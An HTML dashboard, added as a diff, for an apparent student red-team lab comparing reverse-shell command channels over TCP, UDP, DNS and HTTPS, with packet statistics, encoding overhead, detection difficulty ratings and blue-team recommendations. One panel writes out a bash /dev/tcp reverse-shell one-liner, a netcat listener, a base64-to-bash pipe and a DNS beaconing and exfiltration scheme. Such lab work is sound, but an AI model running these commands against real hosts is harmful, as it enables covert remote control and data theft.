@@ -1,0 +1,500 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Red Team Lab — Live Dashboard</title>
+<style>
+:root{--bg:#0b1220;--p:#111a2e;--p2:#16213a;--ln:#22304d;--tx:#e6edf7;--mu:#8a9bb8;--cy:#22d3ee;--bl:#3b82f6;--gr:#34d399;--or:#fb923c;--rd:#f87171;}
+*{box-sizing:border-box;margin:0;padding:0}
+body{background:var(--bg);color:var(--tx);font:14px/1.5 'Segoe UI',system-ui,sans-serif;display:flex;min-height:100vh}
+.side{width:220px;min-height:100vh;background:var(--p);border-right:1px solid var(--ln);display:flex;flex-direction:column;position:fixed;top:0;left:0;bottom:0;z-index:10}
+.brand{padding:20px 16px 14px;border-bottom:1px solid var(--ln)}
+.brand h2{font-size:14px;font-weight:700;color:var(--cy)}
+.brand small{color:var(--mu);font-size:11px;display:block;margin-top:2px}
+.nav-link{display:flex;align-items:center;gap:10px;padding:11px 16px;color:var(--mu);cursor:pointer;border:none;background:none;width:100%;text-align:left;font:inherit;font-size:13px;border-left:3px solid transparent}
+.nav-link:hover{background:var(--p2);color:var(--tx)}
+.nav-link.active{background:var(--p2);color:var(--cy);border-left-color:var(--cy)}
+main{margin-left:220px;flex:1;display:flex;flex-direction:column}
+.topbar{background:var(--bg);border-bottom:1px solid var(--ln);padding:14px 28px;display:flex;align-items:center;justify-content:space-between;position:sticky;top:0;z-index:5}
+.topbar h1{font-size:18px;font-weight:600}
+.live-badge{display:flex;align-items:center;gap:6px;font-size:12px;color:var(--gr)}
+.pulse{width:8px;height:8px;border-radius:50%;background:var(--gr);animation:pulse 1.5s infinite}
+@keyframes pulse{0%,100%{opacity:1}50%{opacity:.3}}
+.content{padding:24px 28px 48px;display:flex;flex-direction:column;gap:18px}
+.grid{display:grid;gap:14px}
+.g5{grid-template-columns:repeat(5,1fr)}
+.g2{grid-template-columns:1fr 1fr}
+.g4{grid-template-columns:repeat(4,1fr)}
+.card{background:var(--p);border:1px solid var(--ln);border-radius:10px;padding:16px}
+.card .lbl{color:var(--mu);font-size:12px;margin-bottom:4px}
+.card .val{font-size:26px;font-weight:700;font-variant-numeric:tabular-nums;transition:color .3s}
+.card .sub{color:var(--mu);font-size:11px;margin-top:4px}
+.panel{background:var(--p);border:1px solid var(--ln);border-radius:10px;padding:18px}
+.panel h3{font-size:14px;font-weight:600;margin-bottom:14px}
+.tw{overflow-x:auto}
+table{width:100%;border-collapse:collapse;font-size:12.5px}
+th{color:var(--mu);font-weight:500;padding:8px 10px;border-bottom:1px solid var(--ln);text-align:left;white-space:nowrap}
+td{padding:9px 10px;border-bottom:1px solid var(--ln);vertical-align:top}
+tr:last-child td{border-bottom:none}
+tr:hover td{background:var(--p2)}
+.mono{font-family:ui-monospace,Consolas,monospace;font-size:12px}
+.badge{display:inline-block;padding:2px 8px;border-radius:12px;font-size:11px;font-weight:600;border:1px solid}
+.badge.plain{color:var(--cy);border-color:var(--cy)}
+.badge.obfuscated{color:var(--or);border-color:var(--or)}
+.badge.tcp{color:#22d3ee;border-color:#22d3ee}
+.badge.udp{color:#a78bfa;border-color:#a78bfa}
+.badge.dns{color:#34d399;border-color:#34d399}
+.badge.https{color:#3b82f6;border-color:#3b82f6}
+.badge.live{color:var(--gr);border-color:var(--gr)}
+.badge.cached{color:var(--mu);border-color:var(--mu)}
+.cy{color:var(--cy)}.bl{color:var(--bl)}.gr{color:var(--gr)}.or{color:var(--or)}.rd{color:var(--rd)}
+.bar-chart{display:flex;align-items:flex-end;gap:6px;height:200px;padding:0 4px 0}
+.bar-wrap{flex:1;display:flex;flex-direction:column;align-items:center;gap:4px;height:100%}
+.bar-val{font-size:11px;color:var(--tx);font-weight:600}
+.bar-container{display:flex;align-items:flex-end;height:160px;width:100%}
+.bar-col{width:100%;border-radius:4px 4px 0 0;min-height:4px;transition:height .5s ease}
+.bar-label{font-size:10px;color:var(--mu);text-align:center;white-space:nowrap}
+.ovh-row{display:flex;align-items:center;gap:10px;margin-bottom:10px}
+.ovh-label{width:200px;font-size:12px;color:var(--mu)}
+.ovh-bar-bg{flex:1;height:18px;background:var(--p2);border-radius:4px;overflow:hidden}
+.ovh-bar-fill{height:100%;border-radius:4px;transition:width .5s}
+.ovh-pct{width:60px;text-align:right;font-size:12px;font-weight:600}
+.page{display:none}.page.active{display:flex;flex-direction:column;gap:18px}
+.attack-grid{display:grid;grid-template-columns:repeat(4,1fr);gap:10px}
+.attack-card{background:var(--p2);border:1px solid var(--ln);border-radius:8px;padding:12px}
+.attack-card .tid{font-size:11px;color:var(--cy);font-family:monospace;margin-bottom:4px}
+.attack-card .tname{font-size:12px;font-weight:600;margin-bottom:4px}
+.attack-card .tch{font-size:11px;color:var(--mu)}
+.info-box{background:var(--p2);border:1px solid var(--ln);border-radius:8px;padding:14px;font-size:12px;line-height:2}
+dl.info{display:grid;grid-template-columns:160px 1fr;gap:8px 12px;font-size:13px}
+dl.info dt{color:var(--mu)}dl.info dd{margin:0}
+.matrix th,.matrix td{text-align:center}
+.matrix td:first-child{text-align:left;font-weight:600}
+.err{color:var(--or);font-size:13px;padding:12px;background:var(--p2);border-radius:6px;border:1px solid var(--or)}
+.flash{animation:flash .6s}
+@keyframes flash{0%,100%{background:transparent}50%{background:#22d3ee22}}
+@media(max-width:900px){.g5,.g4{grid-template-columns:repeat(2,1fr)}.g2{grid-template-columns:1fr}.side{width:180px}main{margin-left:180px}}
+</style>
+</head>
+<body>
+
+<nav class="side">
+  <div class="brand">
+    <h2>🔴 REDTEAM LAB</h2>
+    <small>CYBER-N201 · Project 05 · Live</small>
+  </div>
+  <button class="nav-link active" onclick="go('overview')">📊 Overview</button>
+  <button class="nav-link" onclick="go('protocols')">🔀 Protocol Comparison</button>
+  <button class="nav-link" onclick="go('bindrev')">⚡ Bind vs Reverse</button>
+  <button class="nav-link" onclick="go('traffic')">📡 Traffic Analysis</button>
+  <button class="nav-link" onclick="go('encoding')">🔐 Encoding & Obfuscation</button>
+  <button class="nav-link" onclick="go('reports')">📋 Results & Reports</button>
+</nav>
+
+<main>
+  <div class="topbar">
+    <h1 id="page-title">Overview Dashboard</h1>
+    <div style="display:flex;align-items:center;gap:14px">
+      <span id="last-updated" style="font-size:12px;color:var(--mu)">Loading...</span>
+      <div class="live-badge"><div class="pulse"></div> LIVE</div>
+    </div>
+  </div>
+  <div class="content">
+
+<!-- PAGE: OVERVIEW -->
+<div class="page active" id="page-overview">
+  <div class="grid g5" id="stat-cards">
+    <div class="card"><div class="lbl">Total Packets</div><div class="val cy" id="stat-total">—</div><div class="sub">All captures</div></div>
+    <div class="card"><div class="lbl">Protocols</div><div class="val bl">4</div><div class="sub">TCP · UDP · DNS · HTTPS</div></div>
+    <div class="card"><div class="lbl">Captures</div><div class="val gr">8</div><div class="sub">Plain + Obfuscated each</div></div>
+    <div class="card"><div class="lbl">Live reads</div><div class="val" id="stat-live" style="color:var(--or)">—</div><div class="sub">from pcap files</div></div>
+    <div class="card"><div class="lbl">Last refresh</div><div class="val" id="stat-time" style="font-size:14px;color:var(--mu)">—</div><div class="sub">auto every 3s</div></div>
+  </div>
+
+  <div class="grid g2">
+    <div class="panel">
+      <h3>Packet Count per Capture</h3>
+      <div class="bar-chart" id="bar-pkts"></div>
+    </div>
+    <div class="panel">
+      <h3>Encoding Overhead (12 B small command)</h3>
+      <div id="ovh-bars" style="padding:4px 0">
+        <div class="ovh-row"><span class="ovh-label">TCP Plain</span><div class="ovh-bar-bg"><div class="ovh-bar-fill" style="width:0%;background:#22d3ee"></div></div><span class="ovh-pct cy">0%</span></div>
+        <div class="ovh-row"><span class="ovh-label">TCP Obf (Base64)</span><div class="ovh-bar-bg"><div class="ovh-bar-fill" style="width:3%;background:#22d3ee88"></div></div><span class="ovh-pct" style="color:#22d3ee88">33%</span></div>
+        <div class="ovh-row"><span class="ovh-label">UDP Plain</span><div class="ovh-bar-bg"><div class="ovh-bar-fill" style="width:0%;background:#a78bfa"></div></div><span class="ovh-pct" style="color:#a78bfa">0%</span></div>
+        <div class="ovh-row"><span class="ovh-label">UDP Obf (SecLabCodec)</span><div class="ovh-bar-bg"><div class="ovh-bar-fill" style="width:3%;background:#a78bfa88"></div></div><span class="ovh-pct" style="color:#a78bfa88">33%</span></div>
+        <div class="ovh-row"><span class="ovh-label">DNS Plain</span><div class="ovh-bar-bg"><div class="ovh-bar-fill" style="width:22%;background:#34d399"></div></div><span class="ovh-pct gr">500%</span></div>
+        <div class="ovh-row"><span class="ovh-label">DNS Obf (SecLabDNS)</span><div class="ovh-bar-bg"><div class="ovh-bar-fill" style="width:100%;background:#34d39988"></div></div><span class="ovh-pct" style="color:#34d39988">1850%</span></div>
+        <div class="ovh-row"><span class="ovh-label">HTTPS Plain</span><div class="ovh-bar-bg"><div class="ovh-bar-fill" style="width:12%;background:#3b82f6"></div></div><span class="ovh-pct bl">258%</span></div>
+        <div class="ovh-row"><span class="ovh-label">HTTPS Obf (SecLabHTTPS)</span><div class="ovh-bar-bg"><div class="ovh-bar-fill" style="width:28%;background:#3b82f688"></div></div><span class="ovh-pct" style="color:#3b82f688">600%</span></div>
+      </div>
+    </div>
+  </div>
+
+  <div class="panel">
+    <h3>Capture Summary — Live Data</h3>
+    <div class="tw"><table>
+      <thead><tr><th>Protocol</th><th>Variant</th><th>Packets</th><th>Port</th><th>File</th><th>Source</th></tr></thead>
+      <tbody id="capture-table"><tr><td colspan="6" style="color:var(--mu);text-align:center">Loading data.json...</td></tr></tbody>
+    </table></div>
+  </div>
+</div>
+
+<!-- PAGE: PROTOCOLS -->
+<div class="page" id="page-protocols">
+  <div class="grid g4" id="proto-cards">
+    <div class="card"><div class="lbl">🔵 TCP</div><div class="val cy" id="pc-tcp">—</div><div class="sub">Plain + Obf · Port 4444/4445</div></div>
+    <div class="card"><div class="lbl">🟣 UDP</div><div class="val" style="color:#a78bfa" id="pc-udp">—</div><div class="sub">Plain + Obf · Port 9999</div></div>
+    <div class="card"><div class="lbl">🟢 DNS</div><div class="val gr" id="pc-dns">—</div><div class="sub">Plain + Obf · Port 53</div></div>
+    <div class="card"><div class="lbl">🔷 HTTPS</div><div class="val bl" id="pc-https">—</div><div class="sub">Plain + Obf · Port 8443/443</div></div>
+  </div>
+
+  <div class="panel">
+    <h3>Protocol Statistics</h3>
+    <div class="tw"><table>
+      <thead><tr><th>Protocol</th><th>Variant</th><th>Packets</th><th>Port</th><th>Encryption</th><th>Detection</th></tr></thead>
+      <tbody id="proto-table"></tbody>
+    </table></div>
+  </div>
+
+  <div class="grid g2">
+    <div class="panel">
+      <h3>Detection Difficulty Matrix</h3>
+      <div class="tw"><table class="matrix">
+        <thead><tr><th>Channel</th><th>Plain</th><th>Obfuscated</th></tr></thead>
+        <tbody>
+          <tr><td>TCP</td><td>🟢 Trivial</td><td>🟡 Easy</td></tr>
+          <tr><td>UDP</td><td>🟢 Trivial</td><td>🟡 Easy</td></tr>
+          <tr><td>DNS</td><td>🟡 Moderate</td><td>🟠 Hard</td></tr>
+          <tr><td>HTTPS</td><td>🟠 Hard</td><td>🟠 Hard</td></tr>
+        </tbody>
+      </table></div>
+    </div>
+    <div class="panel">
+      <h3>ATT&CK Techniques</h3>
+      <div class="attack-grid">
+        <div class="attack-card"><div class="tid">T1071.001</div><div class="tname">Web Protocols</div><div class="tch">HTTPS channel</div></div>
+        <div class="attack-card"><div class="tid">T1071.004</div><div class="tname">DNS</div><div class="tch">DNS C2</div></div>
+        <div class="attack-card"><div class="tid">T1059.004</div><div class="tname">Unix Shell</div><div class="tch">All channels</div></div>
+        <div class="attack-card"><div class="tid">T1041</div><div class="tname">Exfil C2</div><div class="tch">Output exfil</div></div>
+        <div class="attack-card"><div class="tid">T1573.001</div><div class="tname">Sym Crypto</div><div class="tch">SecLabCodec XOR</div></div>
+        <div class="attack-card"><div class="tid">T1132.001</div><div class="tname">Encoding</div><div class="tch">Base64/Base32</div></div>
+        <div class="attack-card"><div class="tid">T1095</div><div class="tname">Non-App Layer</div><div class="tch">UDP channel</div></div>
+        <div class="attack-card"><div class="tid">T1571</div><div class="tname">Non-Std Port</div><div class="tch">4444/4445/8443</div></div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- PAGE: BIND VS REVERSE -->
+<div class="page" id="page-bindrev">
+  <div class="grid g2">
+    <div class="panel">
+      <h3>⚡ Bind Shell</h3>
+      <dl class="info">
+        <dt>Who connects</dt><dd>Operator → connects TO victim</dd>
+        <dt>Who listens</dt><dd>Victim opens port and waits</dd>
+        <dt>Direction</dt><dd>Inbound → to target</dd>
+        <dt>Firewall</dt><dd>❌ Needs open inbound port — usually blocked</dd>
+        <dt>Lab result</dt><dd><span class="or">Not used — blocked by lab rules</span></dd>
+      </dl>
+    </div>
+    <div class="panel">
+      <h3>🔄 Reverse Shell ← Our Choice</h3>
+      <dl class="info">
+        <dt>Who connects</dt><dd>Victim → connects OUT to attacker</dd>
+        <dt>Who listens</dt><dd>Attacker runs nc -lvnp</dd>
+        <dt>Direction</dt><dd>Outbound ← from target</dd>
+        <dt>Firewall</dt><dd>✓ Uses outbound — allowed by most firewalls</dd>
+        <dt>Lab result</dt><dd><span class="gr">✓ Used across all 4 channels successfully</span></dd>
+      </dl>
+    </div>
+  </div>
+  <div class="panel">
+    <h3>Comparison Table</h3>
+    <div class="tw"><table>
+      <thead><tr><th>Factor</th><th>Bind</th><th>Reverse</th><th>Winner</th></tr></thead>
+      <tbody>
+        <tr><td>Firewall bypass</td><td>❌ Needs inbound port</td><td>✓ Outbound mimics normal</td><td>🔄 Reverse</td></tr>
+        <tr><td>NAT traversal</td><td>❌ Victim behind NAT = fail</td><td>✓ Victim initiates</td><td>🔄 Reverse</td></tr>
+        <tr><td>IDS evasion</td><td>❌ Listening port is IOC</td><td>✓ Outbound = less suspicious</td><td>🔄 Reverse</td></tr>
+        <tr><td>Reliability</td><td>✓ Attacker controls timing</td><td>✓ Auto-reconnect on exec</td><td>Tie</td></tr>
+        <tr><td>Lab success</td><td>❌ Blocked by firewall</td><td>✓ 100% success</td><td>🔄 Reverse</td></tr>
+      </tbody>
+    </table></div>
+  </div>
+  <div class="grid g2">
+    <div class="panel"><h3>TCP Reverse Shell</h3>
+      <div class="info-box" style="font-family:monospace">
+        <div style="color:var(--mu)"># Attacker listens</div>
+        <div><span class="cy">nc -lvnp 4444</span></div>
+        <br><div style="color:var(--mu)"># Victim connects back</div>
+        <div><span class="or">bash -i &gt;&amp; /dev/tcp/10.10.50.10/4444 0&gt;&amp;1</span></div>
+        <br><div style="color:var(--mu)"># Obfuscated (port 4445)</div>
+        <div><span class="or">echo "YmFzaC1pPi4uLg==" | base64 -d | bash</span></div>
+      </div>
+    </div>
+    <div class="panel"><h3>DNS Reverse Shell</h3>
+      <div class="info-box" style="font-family:monospace">
+        <div style="color:var(--mu)"># Agent beacons every 5s</div>
+        <div><span class="cy">dig agentid.beacon.shell.lab @ns</span></div>
+        <br><div style="color:var(--mu)"># Server sends command in TXT</div>
+        <div><span class="or">TXT "whoami" → agent executes</span></div>
+        <br><div style="color:var(--mu)"># Output exfil via DNS</div>
+        <div><span class="or">0.0.1.chunk.out.agentid.shell.lab</span></div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- PAGE: TRAFFIC ANALYSIS -->
+<div class="page" id="page-traffic">
+  <div class="grid g4">
+    <div class="card"><div class="lbl">Total Packets</div><div class="val cy" id="t-total">—</div><div class="sub">All 8 captures</div></div>
+    <div class="card"><div class="lbl">HTTPS Bytes</div><div class="val bl">135,249 B</div><div class="sub">Plain 45,455 + Obf 89,794</div></div>
+    <div class="card"><div class="lbl">Avg Pkt Size (HTTPS)</div><div class="val gr">248–256 B</div><div class="sub">Plain vs Obfuscated</div></div>
+    <div class="card"><div class="lbl">DNS Beacon Interval</div><div class="val or">5 sec</div><div class="sub">per agent cycle</div></div>
+  </div>
+
+  <div class="panel">
+    <h3>Detailed Capture Metrics — Live</h3>
+    <div class="tw"><table>
+      <thead><tr><th>Protocol</th><th>Variant</th><th>File</th><th>Packets</th><th>Port</th><th>Notes</th></tr></thead>
+      <tbody id="traffic-table"></tbody>
+    </table></div>
+  </div>
+
+  <div class="panel">
+    <h3>Wireshark Filters</h3>
+    <div class="info-box" style="font-family:monospace;line-height:2.4">
+      <div><span class="cy">TCP Plain:   </span> <span class="or">tcp.port == 4444</span></div>
+      <div><span class="cy">TCP Obf:     </span> <span class="or">tcp.port == 4445</span></div>
+      <div><span class="cy">UDP:         </span> <span class="or">udp.port == 9999</span></div>
+      <div><span class="cy">DNS Plain:   </span> <span class="or">dns &amp;&amp; ip.addr == 192.168.56.101</span></div>
+      <div><span class="cy">DNS Obf:     </span> <span class="or">dns &amp;&amp; dns.qry.name contains "shell.lab"</span></div>
+      <div><span class="cy">HTTPS Plain: </span> <span class="or">tcp.port == 8443</span></div>
+      <div><span class="cy">HTTPS Obf:   </span> <span class="or">tcp.port == 443 &amp;&amp; tls</span></div>
+    </div>
+  </div>
+</div>
+
+<!-- PAGE: ENCODING -->
+<div class="page" id="page-encoding">
+  <div class="grid" style="grid-template-columns:1fr 1fr 1fr">
+    <div class="card"><div class="lbl">SecLabCodec Classes</div><div class="val cy" style="font-size:16px">3</div><div class="sub">SecLabCodec · DNSCodec · HTTPSCodec</div></div>
+    <div class="card"><div class="lbl">Algorithm</div><div class="val bl" style="font-size:16px">SHA-256 CTR</div><div class="sub">IV(4B) + XOR keystream</div></div>
+    <div class="card"><div class="lbl">IV Proof</div><div class="val gr" style="font-size:16px">✓ Verified</div><div class="sub">Same input → different ciphertext</div></div>
+  </div>
+  <div class="panel">
+    <h3>Packet Structure</h3>
+    <div class="info-box" style="text-align:center">
+      <div style="display:flex;justify-content:center;gap:0;flex-wrap:wrap">
+        <div style="background:#22304d;border:1px solid #22d3ee;padding:10px 20px;border-radius:4px 0 0 4px"><span class="cy">IV</span><br><span style="color:var(--mu);font-size:11px">4 bytes</span></div>
+        <div style="background:#22304d;border:1px solid #3b82f6;border-left:none;padding:10px 20px"><span class="bl">Orig_Len</span><br><span style="color:var(--mu);font-size:11px">4 bytes</span></div>
+        <div style="background:#22304d;border:1px solid #34d399;border-left:none;padding:10px 40px"><span class="gr">Encrypted Data</span><br><span style="color:var(--mu);font-size:11px">variable</span></div>
+        <div style="background:#22304d;border:1px solid #fb923c;border-left:none;padding:10px 20px;border-radius:0 4px 4px 0"><span class="or">Padding</span><br><span style="color:var(--mu);font-size:11px">4–16 bytes</span></div>
+      </div>
+    </div>
+  </div>
+  <div class="panel">
+    <h3>Overhead Table</h3>
+    <div class="tw"><table>
+      <thead><tr><th>Channel</th><th>Codec</th><th>Raw</th><th>Encoded</th><th>Overhead</th><th>Large (4015B)</th><th>Large Overhead</th></tr></thead>
+      <tbody>
+        <tr><td><span class="badge tcp">TCP</span></td><td>None</td><td>12 B</td><td>12 B</td><td class="gr">0%</td><td>4015 B</td><td class="gr">0%</td></tr>
+        <tr><td><span class="badge tcp">TCP</span></td><td>Base64</td><td>12 B</td><td>16 B</td><td class="cy">33%</td><td>5353 B</td><td class="cy">33%</td></tr>
+        <tr><td><span class="badge https">HTTPS</span></td><td>TLS only</td><td>12 B</td><td>43 B</td><td class="or">258%</td><td>4046 B</td><td class="gr">0.77%</td></tr>
+        <tr><td><span class="badge https">HTTPS</span></td><td>SecLabHTTPS</td><td>12 B</td><td>84 B</td><td class="rd">600%</td><td>5412 B</td><td class="or">34.79%</td></tr>
+        <tr><td><span class="badge dns">DNS</span></td><td>None</td><td>12 B</td><td>72 B</td><td class="or">500%</td><td>—</td><td>—</td></tr>
+        <tr><td><span class="badge dns">DNS</span></td><td>SecLabDNS</td><td>12 B</td><td>234 B</td><td class="rd">1850%</td><td>—</td><td>—</td></tr>
+      </tbody>
+    </table></div>
+  </div>
+  <div class="panel">
+    <h3>IV Randomness Proof</h3>
+    <div class="tw"><table>
+      <thead><tr><th>Run</th><th>Command</th><th>Ciphertext sample</th><th>DNS Label Length</th></tr></thead>
+      <tbody>
+        <tr><td>Run 1</td><td class="mono">hostname</td><td class="mono cy">a3f2...c1 (IV₁)</td><td>42 B</td></tr>
+        <tr><td>Run 2</td><td class="mono">hostname</td><td class="mono or">7d9e...88 (IV₂)</td><td>32 B</td></tr>
+      </tbody>
+    </table></div>
+    <div style="margin-top:12px;padding:10px 14px;background:var(--p2);border-radius:6px;font-size:13px;color:var(--mu)">
+      ✅ Same plaintext → <strong style="color:var(--tx)">different ciphertext</strong> per run → IV is randomly generated → replay-safe
+    </div>
+  </div>
+</div>
+
+<!-- PAGE: REPORTS -->
+<div class="page" id="page-reports">
+  <div class="grid g4">
+    <div class="card"><div class="lbl">Environment</div><div class="val cy" style="font-size:14px">seclab-net</div><div class="sub">Isolated · Synthetic data only</div></div>
+    <div class="card"><div class="lbl">Team</div><div class="val bl">7</div><div class="sub">Members · 4 roles</div></div>
+    <div class="card"><div class="lbl">Deliverables</div><div class="val gr">5</div><div class="sub">3 PDFs + 2 Dashboards</div></div>
+    <div class="card"><div class="lbl">Status</div><div class="val" style="color:var(--gr);font-size:14px">✓ COMPLETE</div><div class="sub">All captures verified</div></div>
+  </div>
+  <div class="panel">
+    <h3>CSV Data from capture_log.csv</h3>
+    <div id="csv-section"><div style="color:var(--mu)">Loading...</div></div>
+  </div>
+  <div class="panel">
+    <h3>Blue Team Recommendations</h3>
+    <div class="tw"><table>
+      <thead><tr><th>#</th><th>Recommendation</th><th>Target</th></tr></thead>
+      <tbody>
+        <tr><td>1</td><td>Block non-HTTP/S on ports 4444, 4445, 9999</td><td>TCP, UDP</td></tr>
+        <tr><td>2</td><td>DNS RPZ + anomaly on query rate and label length</td><td>DNS</td></tr>
+        <tr><td>3</td><td>TLS inspection proxy for internal hosts</td><td>HTTPS</td></tr>
+        <tr><td>4</td><td>Alert: outbound to unknown IPs on port 53</td><td>DNS</td></tr>
+        <tr><td>5</td><td>EDR: detect bash -i &gt;&amp; /dev/tcp pattern</td><td>All TCP</td></tr>
+        <tr><td>6</td><td>Baseline: flag connections with &lt;15 packets</td><td>TCP, UDP</td></tr>
+      </tbody>
+    </table></div>
+  </div>
+</div>
+
+  </div><!-- content -->
+</main>
+
+<script>
+// ── Navigation ──────────────────────────────────────────────
+const PAGES = {
+  overview:'Overview Dashboard', protocols:'Protocol Comparison',
+  bindrev:'Bind vs Reverse Shell', traffic:'Traffic Analysis',
+  encoding:'Encoding & Obfuscation', reports:'Results & Reports'
+};
+function go(key) {
+  document.querySelectorAll('.nav-link').forEach(b => {
+    b.classList.toggle('active', b.getAttribute('onclick') === `go('${key}')`);
+  });
+  document.getElementById('page-title').textContent = PAGES[key];
+  document.querySelectorAll('.page').forEach(p => p.classList.remove('active'));
+  document.getElementById('page-' + key).classList.add('active');
+  window.scrollTo(0,0);
+}
+
+// ── Colors & helpers ─────────────────────────────────────────
+const C = {TCP:'#22d3ee',UDP:'#a78bfa',DNS:'#34d399',HTTPS:'#3b82f6'};
+const NOTES = {
+  'TCP Plain':'SYN/ACK + raw shell','TCP Obfuscated':'Base64 encoded cmds',
+  'UDP Plain':'Stop-and-Wait ARQ','UDP Obfuscated':'SecLabCodec V2 XOR',
+  'DNS Plain':'4 cmds: whoami/hostname/id/uname','DNS Obfuscated':'Base32 labels ≤50 chars',
+  'HTTPS Plain':'TLS 1.2/1.3 per beacon','HTTPS Obfuscated':'JSON telemetry_id wrapper'
+};
+const ENC = {
+  'TCP Plain':'None','TCP Obfuscated':'Base64',
+  'UDP Plain':'Binary header','UDP Obfuscated':'SecLabCodec XOR',
+  'DNS Plain':'None','DNS Obfuscated':'SecLabDNS + Base32',
+  'HTTPS Plain':'TLS 1.2/1.3','HTTPS Obfuscated':'TLS + SecLabHTTPS'
+};
+const DET = {
+  'TCP Plain':'🟢 Trivial','TCP Obfuscated':'🟡 Easy',
+  'UDP Plain':'🟢 Trivial','UDP Obfuscated':'🟡 Easy',
+  'DNS Plain':'🟡 Moderate','DNS Obfuscated':'🟠 Hard',
+  'HTTPS Plain':'🟠 Hard','HTTPS Obfuscated':'🟠 Hard'
+};
+
+// ── Render functions ─────────────────────────────────────────
+let prevTotal = 0;
+
+function renderAll(d) {
+  const caps = d.captures || [];
+
+  // ── Stat cards
+  const totalEl = document.getElementById('stat-total');
+  if (d.total_pkts !== prevTotal) { totalEl.classList.add('flash'); setTimeout(()=>totalEl.classList.remove('flash'),700); }
+  totalEl.textContent = d.total_pkts.toLocaleString();
+  prevTotal = d.total_pkts;
+  document.getElementById('stat-live').textContent = caps.filter(c=>c.live).length + ' / 8';
+  document.getElementById('stat-time').textContent = (d.updated||'').slice(11,19);
+  document.getElementById('last-updated').textContent = 'Updated: ' + (d.updated||'—');
+  document.getElementById('t-total').textContent = d.total_pkts.toLocaleString();
+
+  // ── Bar chart
+  const max = Math.max(...caps.map(c=>c.pkts), 1);
+  document.getElementById('bar-pkts').innerHTML = caps.map(c => {
+    const pct = Math.max(2, (c.pkts/max*100)).toFixed(1);
+    const col = C[c.proto] + (c.variant==='obfuscated'?'99':'');
+    return `<div class="bar-wrap">
+      <div class="bar-val">${c.pkts}</div>
+      <div class="bar-container"><div class="bar-col" style="background:${col};height:${pct}%"></div></div>
+      <div class="bar-label">${c.proto}<br>${c.variant==='plain'?'Plain':'Obf'}</div>
+    </div>`;
+  }).join('');
+
+  // ── Capture table (overview)
+  document.getElementById('capture-table').innerHTML = caps.map(c =>
+    `<tr>
+      <td><span class="badge ${c.proto.toLowerCase()}">${c.proto}</span></td>
+      <td><span class="badge ${c.variant}">${c.variant==='plain'?'Plain':'Obfuscated'}</span></td>
+      <td><b>${c.pkts}</b></td>
+      <td>${c.port}</td>
+      <td class="mono">${c.file}</td>
+      <td><span class="badge ${c.live?'live':'cached'}">${c.live?'🟢 live':'cached'}</span></td>
+    </tr>`
+  ).join('');
+
+  // ── Proto cards
+  const sum = proto => caps.filter(c=>c.proto===proto).reduce((s,c)=>s+c.pkts,0);
+  document.getElementById('pc-tcp').textContent   = sum('TCP');
+  document.getElementById('pc-udp').textContent   = sum('UDP');
+  document.getElementById('pc-dns').textContent   = sum('DNS');
+  document.getElementById('pc-https').textContent = sum('HTTPS');
+
+  // ── Proto table
+  document.getElementById('proto-table').innerHTML = caps.map(c =>
+    `<tr>
+      <td><span class="badge ${c.proto.toLowerCase()}">${c.proto}</span></td>
+      <td><span class="badge ${c.variant}">${c.variant==='plain'?'Plain':'Obfuscated'}</span></td>
+      <td><b>${c.pkts}</b></td>
+      <td>${c.port}</td>
+      <td>${ENC[c.name]||'—'}</td>
+      <td>${DET[c.name]||'—'}</td>
+    </tr>`
+  ).join('');
+
+  // ── Traffic table
+  document.getElementById('traffic-table').innerHTML = caps.map(c =>
+    `<tr>
+      <td><span class="badge ${c.proto.toLowerCase()}">${c.proto}</span></td>
+      <td><span class="badge ${c.variant}">${c.variant==='plain'?'Plain':'Obfuscated'}</span></td>
+      <td class="mono">${c.file}</td>
+      <td><b>${c.pkts}</b></td>
+      <td>${c.port}</td>
+      <td style="color:var(--mu);font-size:12px">${NOTES[c.name]||'—'}</td>
+    </tr>`
+  ).join('');
+
+  // ── CSV section
+  const csv = d.csv||[];
+  if (csv.length > 0) {
+    const keys = Object.keys(csv[0]);
+    document.getElementById('csv-section').innerHTML =
+      `<div class="tw"><table>
+        <thead><tr>${keys.map(k=>`<th>${k}</th>`).join('')}</tr></thead>
+        <tbody>${csv.map(r=>`<tr>${keys.map(k=>`<td class="mono">${r[k]||''}</td>`).join('')}</tr>`).join('')}</tbody>
+      </table></div>`;
+  } else {
+    document.getElementById('csv-section').innerHTML =
+      '<div style="color:var(--mu);font-size:13px">capture_log.csv not found or empty — run live_capture.py from ~/captures/</div>';
+  }
+}
+
+// ── Fetch loop ───────────────────────────────────────────────
+async function refresh() {
+  try {
+    const r = await fetch('data.json?t=' + Date.now());
+    if (!r.ok) throw new Error('HTTP ' + r.status);
+    const d = await r.json();
+    renderAll(d);
+  } catch(e) {
+    document.getElementById('last-updated').textContent = '⚠ data.json not found — run live_capture.py';
+  }
+}
+
+refresh();
+setInterval(refresh, 3000);
+</script>
+</body>
+</html>
